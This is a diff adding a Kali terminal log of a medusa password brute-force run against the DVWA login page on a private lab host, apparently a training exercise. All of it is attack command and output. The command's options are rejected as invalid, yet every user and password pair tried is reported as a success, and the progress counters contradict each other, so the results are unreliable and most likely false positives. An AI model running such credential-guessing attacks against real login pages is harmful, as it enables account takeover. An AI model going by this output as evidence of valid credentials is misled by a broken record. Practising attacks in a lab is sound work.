@@ -1,0 +1,49 @@
+┌──(anderson㉿kali)-[~]
+└─$ medusa -h 192.168.56.101 -U users.txt -P pass.txt -M http -m PAGE:'/dvwa/login.php' -m FORM: 'username=^USER^&password=^PASS^&Login=login' -m 'FAIL=Login failed' -t 6
+Medusa v2.3 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks <jmk@foofus.net>
+
+WARNING: WARNING: Invalid method: PAGE.
+WARNING: Invalid method: FORM.
+WARNING: WARNING: Invalid method: PAGE.
+WARNING: Invalid method: FORM.
+WARNING: Invalid method: FAIL=Login failed.
+Invalid method: PAGE.
+WARNING: Invalid method: FORM.
+WARNING: Invalid method: FAIL=Login failed.
+WARNING: Invalid method: PAGE.
+WARNING: Invalid method: FORM.
+WARNING: Invalid method: FAIL=Login failed.
+Invalid method: FAIL=Login failed.
+WARNING: Invalid method: PAGE.
+WARNING: Invalid method: FORM.
+WARNING: Invalid method: FAIL=Login failed.
+WARNING: Invalid method: PAGE.
+WARNING: Invalid method: FORM.
+WARNING: Invalid method: FAIL=Login failed.
+2026-12-15 14:25:00 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: user (1 of 4, 1 complete) Password: password (1 of 4 complete)
+2026-12-15 14:25:00 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: user Password: password [SUCCESS]
+2026-12-15 14:25:00 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: user (1 of 4, 2 complete) Password: 123456 (2 of 4 complete)
+2026-12-15 14:25:00 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: user Password: 123456 [SUCCESS]
+2026-12-15 14:25:00 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: user (1 of 4, 3 complete) Password: qwerty (3 of 4 complete)
+2026-12-15 14:25:00 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: user Password: qwerty [SUCCESS]
+2026-12-15 14:25:00 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: user (1 of 4, 4 complete) Password: msfadmin (4 of 4 complete)
+2026-12-15 14:25:00 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: user Password: msfadmin [SUCCESS]
+2026-12-15 14:25:00 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 4, 5 complete) Password: 123456 (1 of 4 complete)
+2026-12-15 14:25:00 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: msfadmin Password: 123456 [SUCCESS]
+2026-12-15 14:25:00 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 4, 6 complete) Password: password (2 of 4 complete)
+2026-12-15 14:25:00 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: msfadmin Password: password [SUCCESS]
+2026-12-15 14:25:00 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 4, 7 complete) Password: qwerty (3 of 4 complete)
+2026-12-15 14:25:00 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: msfadmin Password: qwerty [SUCCESS]
+2026-12-15 14:25:00 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: root (4 of 4, 9 complete) Password: 123456 (1 of 4 complete)
+2026-12-15 14:25:00 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: root Password: 123456 [SUCCESS]
+2026-12-15 14:25:00 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: admin (3 of 4, 10 complete) Password: 123456 (1 of 4 complete)
+2026-12-15 14:25:00 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: admin Password: 123456 [SUCCESS]
+2026-12-15 14:25:00 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: admin (3 of 4, 11 complete) Password: password (2 of 4 complete)                                                                                 
+2026-12-15 14:25:00 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: admin Password: password [SUCCESS]                                                                                                                                    
+2026-12-15 14:25:00 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: admin (3 of 4, 12 complete) Password: qwerty (3 of 4 complete)                                                                                   
+2026-12-15 14:25:00 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: admin Password: qwerty [SUCCESS]                                                                                                                                      
+2026-12-15 14:25:00 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 4, 13 complete) Password: msfadmin (4 of 4 complete)                                                                              
+2026-12-15 14:25:00 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]                                                                                                                                 
+2026-12-15 14:25:00 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: admin (3 of 4, 14 complete) Password: msfadmin (4 of 4 complete)                                                                                 
+2026-12-15 14:25:00 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: admin Password: msfadmin [SUCCESS]                                                                                                                                    
+                                                                                                                                 
